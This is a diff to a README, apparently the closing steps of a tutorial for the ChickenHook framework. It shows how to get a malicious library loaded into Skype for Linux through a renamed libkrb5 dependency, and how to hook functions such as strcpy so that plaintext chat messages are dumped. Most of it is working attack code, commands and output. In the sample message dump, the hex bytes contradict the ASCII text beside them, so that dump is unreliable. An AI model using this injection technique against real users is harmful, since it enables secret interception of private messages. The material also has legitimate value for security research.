@@ -110,7 +110,7 @@ libkrb5support.so.0.cpp
 ```
 This file contains the symbols we have to export within our malicious library.
 
-#### 4. Add symbols to your library
+### 4. Add symbols to your library
 
 In CMakeLists.txt in linuxTest/skypeAttack you have to add the "libkrb5support.so.0.cpp" entry to add_library:
 
@@ -147,7 +147,7 @@ set_property(TARGET skypeAttack PROPERTY CXX_STANDARD 11)
 set_property(TARGET skypeAttack PROPERTY POSITION_INDEPENDENT_CODE ON)
 ```
 
-#### 5. build your library
+### 5. build your library
 
 change back to build/linuxTest/skypeAttack
 and run again make
@@ -162,7 +162,7 @@ output:
 [100%] Built target skypeAttack
 ```
 
-#### 6. Change libskypeAttack.so name
+### 6. Change libskypeAttack.so name
 
 Now we have to rename our malicious library to the name staticInjector generated for us. Let's have a look into libkrb5.so's dependency table:
 ```
@@ -199,9 +199,101 @@ Now add your folder to LD_LIBRARY_PATH:
 
 > Instead you can copy libaaaaaaaaaaaaa.so into /usr/lib/x86_64-linux-gnu/ but be careful! This can break your OS!
 
-7. Start skype
+### 7. Start skype
 Now run
 
 ```
 /usr/share/skypeforlinux/skypeforlinux
 ```
+
+You should see output like:
+
+```
+/usr/share/skypeforlinux/skypeforlinux: libaaaaaaaaaaaaa.so: no version information available (required by libkrb5.so.3)
+You are hacked 2096
+installHooks <2097> <(null)>
+Waiting for hooks... 
+/usr/share/skypeforlinux/skypeforlinux: libaaaaaaaaaaaaa.so: no version information available (required by libkrb5.so.3)
+You are hacked 2099
+installHooks <2100> <true>
+[...]
+```
+
+and after a while you should see output like:
+
+```
+[...]
+00F0 : _.[.rH...cIa...H 5F 0B 5B D8 72 48 F9 D6 E2 63 49 61 80 C2 FF 48 
+0100 : @>.I...U...%.1.. 40 3E F7 49 FB 03 0C 55 87 04 B4 25 A5 31 F9 A0 
+0110 : .......x...|..(. 94 DD 18 12 96 86 8B 78 EE 8B FC 7C C2 FB 28 C6 
+0120 : ....GtKX...q.... AA E5 89 98 47 74 4B 58 88 B2 CB 71 DF FE D5 BE 
+0130 : ........{...o... EC E0 98 A0 DA 96 B8 F4 7B 05 B2 AA 6F 98 A5 D6 
+0140 : I...3.e.o...T.'. 49 1E 03 92 33 97 65 92 6F 8C B2 0B 54 03 27 D1 
+0150 : `..A.o_..i.*.... 60 E6 F8 41 E0 6F 5F 1F 94 69 D1 2A F9 A3 8D BE 
+0160 : ....Q...2-.X'6 W F1 A8 16 FA 51 0D E6 F7 32 2D AE 58 27 36 20 57 
+0170 : Z&......x..0.epc 5A 26 B3 CA AA CA EB F8 78 DC C0 30 AA 65 70 63 
+[...]
+```
+
+Now let's write a message in skype "ok it seems to work nicely" from [YOU] to [YOUR PARTNER]
+and you'll be able to read the message:
+
+```
+0020 : 2759471","compos 32 37 35 39 34 37 31 22 2C 22 63 6F 6D 70 6F 73 
+0030 : etime":"2019-11- 65 74 69 6D 65 22 3A 22 32 30 31 39 2D 31 31 2D 
+0040 : 12T17:53:48.167Z 31 32 54 31 37 3A 35 33 3A 34 38 2E 31 36 37 5A 
+0050 : ","content":"ok  22 2C 22 63 6F 6E 74 65 6E 74 22 3A 22 6F 6B 20 
+0060 : it seems to work 69 63 68 20 73 63 68 61 75 20 6D 61 6C 20 64 65 
+0070 :  nicely","messag 20 6C 6F 67 20 41 41 22 2C 22 6D 65 73 73 61 67 
+0080 : etype":"RichText 65 74 79 70 65 22 3A 22 52 69 63 68 54 65 78 74 
+0090 : ","contenttype": 22 2C 22 63 6F 6E 74 65 6E 74 74 79 70 65 22 3A 
+00A0 : "text","imdispla 22 74 65 78 74 22 2C 22 69 6D 64 69 73 70 6C 61 
+00B0 : yname":"[YOU]","receiverdi 6F 74 68 22 2C 22 72 65 63 65 69 76 65 72 64 69 
+00D0 : splayname":"[YOUR PARTNER]"}.. 74 72 69 20 4D 61 74 74 68 65 69 73 22 7D D7 FC 
+```
+
+### 8. Analyze skype and extend hooks
+Now we're injected into skype and able to write other hooks and hacks.
+
+Therefore you can extend hook.cpp with other hooks, in this case strcpy:
+
+```
+void *installHooks(void *) { // install hooks only once!
+    char *hinit = getenv("HINIT");
+    printf("installHooks <%ld> <%s>\n", gettid(), hinit);
+    [...]
+
+    if (hinit == nullptr) {
+        [...]
+
+        ChickenHook::Hooking::getInstance().hook((void *) &strcpy, (void *) &my_strcpy);
+        [...]
+    }
+
+    return nullptr;
+}
+```
+
+and here the my_strcpy:
+
+```
+char *my_strcpy(char *__dst, const char *__src) {
+    printf("strcpy called [-] ");
+    hex_dump(__src, strlen(__src), std::cout);
+    char *res = nullptr;
+    ChickenHook::Trampoline trampoline;
+    if (ChickenHook::Hooking::getInstance().getTrampolineByAddr((void *) &strcpy, trampoline)) {
+        printf("hooked function call original function");
+        // printLines(hexdump(static_cast<const uint8_t *>(__buf), __count, "read"));
+        trampoline.copyOriginal();
+        res = strcpy(__dst, __src);
+        trampoline.reinstall();
+        return res;
+    } else {
+        printf("hooked function cannot call original function");
+    }
+    return res;
+}
+```
+# Thats it!
+> Have fun and feel free to join our community!
